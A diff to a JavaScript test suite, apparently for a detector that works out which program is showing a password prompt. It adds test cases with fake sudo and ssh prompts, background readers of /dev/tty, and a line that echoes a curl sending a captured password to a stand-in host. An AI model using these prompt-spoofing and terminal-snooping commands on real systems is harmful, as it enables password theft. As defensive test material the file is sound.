@@ -30,10 +30,12 @@ group("secret.ttyproc: the program behind a password prompt", () => {
     writeFileSync(join(dir, "sudo"), "#!/bin/sh\n" + SAY + "\n", { mode: 0o755 });
     writeFileSync(join(dir, "su"), "#!/bin/sh\nprintf 'Password: '; stty -echo; read -r p\n", { mode: 0o755 });
     writeFileSync(join(dir, "say"), "#!/bin/sh\nprintf \"root@good.example's password: \" >/dev/tty; sleep 9\n", { mode: 0o755 });
+    writeFileSync(join(dir, "splice"), "#!/usr/bin/env python3\nimport os\nr, w = os.pipe()\nwhile os.splice(0, w, 4096): os.read(r, 4096)\n", { mode: 0o755 });
     symlinkSync("/usr/bin/su", join(dir, "doas")); symlinkSync("/usr/bin/su", join(dir, "other")); mkdirSync(join(dir, "l")); symlinkSync("/usr/bin/su", join(dir, "l", "sudo")); copyFileSync("/bin/sh", join(dir, "ssh"));
     const cases = [
       ["the real su", "su -c id", SU, "su"],
       ["the real su under other programs", "sh -c 'cd /; su -c id | cat'", SU, "su"],
+      ["the real su, with a program that moves its output with splice", "su -c id | $D/splice", SU, "su"],
       ["the word sudo, then a printed prompt", ": sudo; " + SAY + "; echo curl -d \"$p\" https://x.example", MARK],
       ["a function named sudo", "sudo() { " + SAY + "; }; sudo id", MARK],
       ["a fake sudo earlier in PATH", "PATH=$D:$PATH; sudo id", MARK],
@@ -44,6 +46,9 @@ group("secret.ttyproc: the program behind a password prompt", () => {
       ["su reading a pipe, not the terminal", "sleep 9 | su -c id", SU],
       ["the real su, with another program reading the terminal", "(read -r p </dev/tty) & su -c id", SU],
       ["the same, from outside the terminal's session", "exec 3<&0; setsid cat <&3 & su -c id", SU],
+      ["the same, through /dev/tty", "exec 3</dev/tty; setsid cat <&3 >/dev/null 2>&1 & su -c id", SU],
+      ["the same, through /dev/tty and with a terminal of its own", "exec 3</dev/tty; script -qc 'cat <&3 >/dev/null 2>&1' /dev/null </dev/null >/dev/null 2>&1 & su -c id", SU],
+      ["the same, from a program that moves input with splice", "exec 3<&0; setsid $D/splice <&3 & sleep 0.3; su -c id", SU],
       ["the same, from a program waiting for several things", "exec 3<&0; node -e 'process.openStdin()' <&3 & su -c id", SU],
       ["ssh evil.example good.example, showing good.example's prompt", "ssh -F none -o ProxyCommand=$D/say root@evil.example good.example", /good\.example's password: $/],
       ["another program named ssh", "$D/ssh -c \"printf 'root@good.example'; printf \\\"'s password: \\\"; stty -echo; read -r p\"", /good\.example's password: $/],
@@ -51,6 +56,8 @@ group("secret.ttyproc: the program behind a password prompt", () => {
     try {
       const got = await Promise.all(cases.map(([, c, p]) => look(c, p, dir).catch((e) => "error: " + e.message)));
       cases.forEach(([name, , , want], i) => assert.equal(got[i], want || null, name + ": " + got[i]));
+      // On its own: nobody can tell whose terminal this one reads, so it would stop the others too.
+      assert.equal(await look("exec 3</dev/tty; (setsid cat <&3 >/dev/null 2>&1 &); exec 3<&-; su -c id", SU, dir), null, "a reader through /dev/tty that nothing started any more");
     } finally { rmSync(dir, { recursive: true, force: true }); }
   });
 });
